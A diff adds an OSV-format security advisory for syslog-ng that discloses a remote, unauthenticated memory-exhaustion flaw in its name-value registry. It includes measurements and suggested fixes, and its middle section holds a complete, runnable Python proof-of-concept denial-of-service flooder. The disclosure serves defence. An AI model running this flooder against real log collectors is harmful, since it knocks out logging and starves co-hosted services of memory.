@@ -1,0 +1,63 @@
+{
+  "modified": "2026-11-16T19:26:03Z",
+  "published": "2026-11-16T19:26:02Z",
+  "schema_version": "1.5.0",
+  "id": "GHSA-ch7v-cjmh-j4g2",
+  "details": "## Summary\r\n\r\nEvery unique name-value (NV) name that appears in incoming traffic — SDATA param names in RFC5424 `[sd pname=\"v\"]` elements, or parsed keys via `kv-parser()`/`json-parser()` — is registered **permanently** in a process-global registry (`nv_registry_alloc_handle`, `lib/logmsg/nvtable.c:45-93`), reached eagerly *during parsing* via `modules/syslogformat/syslog-format.c:795` → `lib/logmsg/logmsg.c:417-431`.\r\n\r\nThere is no eviction API, no config knob, and the only bound is `NVHANDLE_MAX_VALUE = (NVHandle)-1` (2^32−1, `lib/logmsg/logmsg.c:2030` / `lib/logmsg/nvtable.h:43`) — at ~150 bytes/name that ceiling is ~600 GB, so host OOM arrives long before it. Superseded descriptor arrays are deliberately kept alive (`lib/logmsg/nvhandle-descriptors.c:52-64`).\r\n\r\nCost is ~130–160 bytes of RSS per unique name, permanent for the daemon's lifetime, cumulative across all connections and senders. Because allocation happens eagerly at parse time, filters and log-path logic downstream cannot mitigate it.\r\n\r\n**The SDATA route requires zero non-default configuration**: any network-facing `syslog()` RFC5424 TCP source at stock options and default `log-msg-size` is affected. The kv/json route affects any `network()`/`tcp()` source whose log path applies a kv/json parser.\r\n\r\n## Impact\r\n\r\nRemote, unauthenticated, attacker-paced permanent memory exhaustion (CWE-770):\r\n\r\n- One 25-second loopback TCP connection added **+1.29 GB of permanent RSS**; a second connection added +491 MB more (cumulative). Independently re-reproduced on a fresh stock-config daemon: +499 MB RSS in 10 s (3.3M unique SDATA names, ~154 B/name), byte-stable after 20 s idle (zero reclamation), +308 MB on a second connection.\r\n- Growth is linear (verified to 8.1M names, no plateau) at ~45–50 MB/s at loopback rates, ~7× wire-to-RSS amplification. A fixed-name-pool negative control measured 0.71–0.99 B/name, pinning growth to unique-name registration rather than message volume.\r\n- The OOM killer preferentially targets the largest-RSS process → collector death and log blackout; co-tenant services suffer under memory pressure. Recovery requires a restart, and the registry refills immediately on resumed attack traffic.\r\n- A slow-drip variant (a few MB/hour) is indistinguishable from a routine \"syslog-ng memory leak\" and likely to be misattributed to queue tuning.\r\n- A cgroup `MemoryMax` merely converts host OOM into a daemon kill — still total collector loss.\r\n\r\nHonest endpoint note: our tests demonstrated up to 1.8 GB of permanent RSS on a 16 MB-baseline daemon rather than an actual OOM kill; what closes the gap to OOM is arithmetic (demonstrated linear slope, zero reclamation, no bound below 2^32 handles), not any unexercised mechanism.\r\n\r\n**CVSS 3.1: 7.5 High — `AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H`** (scored on the zero-config SDATA route).\r\n\r\n## Affected versions\r\n\r\nVerified on `develop` HEAD (tested at 0c308c025, 2026-08-27, and re-verified near 96476dcec / 4.12.0-116). Git history shows the NVHandle was widened 16→32 bits at one point but the registry was never bounded, so all maintained releases are believed affected.\r\n\r\n## Reproduction\r\n\r\nPoint the PoC below at any RFC5424 `syslog(transport(tcp))` source (default route) or a `network()` source feeding `kv-parser()` (`--route kv`), and watch the daemon's RSS:\r\n\r\n```python\r\n#!/usr/bin/env python3\r\n\"\"\"\r\nPoC — syslog-ng unbounded NV-name registry growth (remote memory-exhaustion DoS).\r\n\r\nRoot cause: every unique name-value name a message introduces allocates a PERMANENT\r\nhandle in syslog-ng's process-global name registry (log_msg_get_value_handle,\r\nlib/logmsg/logmsg.c:417-431 -\u003e nv_registry_alloc_handle, lib/logmsg/nvtable.c:45-93).\r\nThere is no eviction and no cap below 2^32 handles; superseded descriptor arrays are\r\ndeliberately kept alive (lib/logmsg/nvhandle-descriptors.c:52-64). Measured cost:\r\n~130-141 bytes RSS per unique name, permanent for daemon lifetime, cumulative across\r\nall connections and senders.\r\n\r\nWorks at DEFAULT log-msg-size against:\r\n  - any RFC5424 `syslog()` TCP source (SDATA param names; zero extra config), or\r\n  - any `network()`/`tcp()` source whose log path applies kv-parser()/json-parser()\r\n    (attacker-chosen keys).\r\n\r\nMeasured on develop HEAD 0c308c025 (2026-08-27): ~335k names/s from one loopback\r\nsender = ~45-50 MB RSS growth per second; 1 GB in ~20-25 s. Growth persists after\r\ntraffic stops (no reclamation).\r\n\r\nUsage:\r\n  poc_h8_registry_growth_dos.py HOST PORT [--route sdata|kv] [--seconds N]\r\n      [--names-per-msg U] [--octet-counted]\r\n\r\n  --route sdata  (default) RFC5424 messages with U unique [h8 pname=\"v\"] params each;\r\n                 use against syslog(transport(tcp)) sources. Framing: octet-counted\r\n                 by default for this route (RFC6587), newline with --no-octet.\r\n  --route kv     RFC3164 messages with U unique key=value pairs in MSG;\r\n                 use against network()/tcp() sources feeding a kv-parser().\r\n\r\nAuthorized security testing only.\r\n\"\"\"\r\nimport argparse\r\nimport os\r\nimport socket\r\nimport sys\r\nimport time\r\n\r\ndef main():\r\n    ap = argparse.ArgumentParser()\r\n    ap.add_argument(\"host\")\r\n    ap.add_argument(\"port\", type=int)\r\n    ap.add_argument(\"--route\", choices=[\"sdata\", \"kv\"], default=\"sdata\")\r\n    ap.add_argument(\"--seconds\", type=float, default=30.0)\r\n    ap.add_argument(\"--names-per-msg\", type=int, default=10)\r\n    ap.add_argument(\"--octet-counted\", action=\"store_true\", default=None)\r\n    ap.add_argument(\"--no-octet\", dest=\"octet_counted\", action=\"store_false\")\r\n    args = ap.parse_args()\r\n\r\n    octet = args.octet_counted\r\n    if octet is None:\r\n        octet = (args.route == \"sdata\")\r\n\r\n    # unique-across-runs prefix so repeated invocations keep growing the registry\r\n    run_id = os.urandom(4).hex()\r\n    s = socket.create_connection((args.host, args.port), timeout=10)\r\n    s.setsockopt(socket.IPPROTO_TCP, socket.TCP_NODELAY, 1)\r\n\r\n    sent_names = 0\r\n    sent_msgs = 0\r\n    t0 = time.monotonic()\r\n    last = t0\r\n    i = 0\r\n    U = args.names_per_msg\r\n    try:\r\n        while time.monotonic() - t0 \u003c args.seconds:\r\n            batch = bytearray()\r\n            for _ in range(200):  # batch messages per send() for throughput\r\n                if args.route == \"sdata\":\r\n                    params = b\"\".join(\r\n                        b' g%s%010d=\"v\"' % (run_id.encode(), i * U + j)\r\n                        for j in range(U))\r\n                    # SD element id constant; unique param names are the growth axis\r\n                    msg = b'\u003c134\u003e1 2026-01-01T00:00:00Z h a - - [h8' + params + b'] x'\r\n                else:\r\n                    pairs = b\" \".join(\r\n                        b\"g%s%010d=v\" % (run_id.encode(), i * U + j)\r\n                        for j in range(U))\r\n                    msg = b\"\u003c134\u003eJan  1 00:00:00 h a: \" + pairs\r\n                if octet:\r\n                    batch += str(len(msg)).encode() + b\" \" + msg\r\n                else:\r\n                    batch += msg + b\"\\n\"\r\n                i += 1\r\n                sent_msgs += 1\r\n                sent_names += U\r\n            s.sendall(batch)\r\n            now = time.monotonic()\r\n            if now - last \u003e= 5:\r\n                rate = sent_names / (now - t0)\r\n                print(f\"[{now-t0:6.1f}s] msgs={sent_msgs} unique_names={sent_names} \"\r\n                      f\"({rate:,.0f} names/s, ~{rate*135/1e6:,.0f} MB RSS/s at \"\r\n                      f\"135 B/name)\", flush=True)\r\n                last = now\r\n    except (BrokenPipeError, ConnectionResetError):\r\n        print(\"connection dropped by target (possible OOM kill / flow control)\")\r\n    finally:\r\n        s.close()\r\n    dt = time.monotonic() - t0\r\n    print(f\"DONE {sent_msgs} msgs, {sent_names} unique names in {dt:.1f}s \"\r\n          f\"(~{sent_names*135/1e6:,.0f} MB permanent RSS at 135 B/name). \"\r\n          f\"Registry growth is permanent: re-run to keep growing.\")\r\n\r\nif __name__ == \"__main__\":\r\n    main()\r\n```\r\n\r\n## Suggested mitigations\r\n\r\nAny effective fix must sit in the parser/registry or at the listener, upstream of the eager allocation:\r\n\r\n- Bound the registry: a cap on dynamically-registered names with reject-or-fallback behavior, or LRU eviction for dynamic (non-static/builtin) handles; and/or\r\n- Make registration lazy or quota'd per source/peer.\r\n\r\nConfig-level defenses (rate limiting) only shape the curve — the registry is cumulative, so any sustained trickle of unique names still grows RSS without bound.\r\n\r\n---\r\nReported by fairuzan. Happy to provide additional traces, measurements, or to test candidate patches.\r\n",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "DHI",
+        "name": "syslog-ng",
+        "purl": "pkg:dhi/syslog-ng"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "4.13.0"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "other",
+        "source_package": "syslog-ng"
+      }
+    },
+    {
+      "package": {
+        "ecosystem": "dhi",
+        "name": "syslog-ng",
+        "purl": "pkg:dhi/syslog-ng"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "4.13.0"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "other",
+        "source_package": "syslog-ng"
+      }
+    }
+  ],
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/syslog-ng/syslog-ng/security/advisories/GHSA-ch7v-cjmh-j4g2"
+    }
+  ]
+}
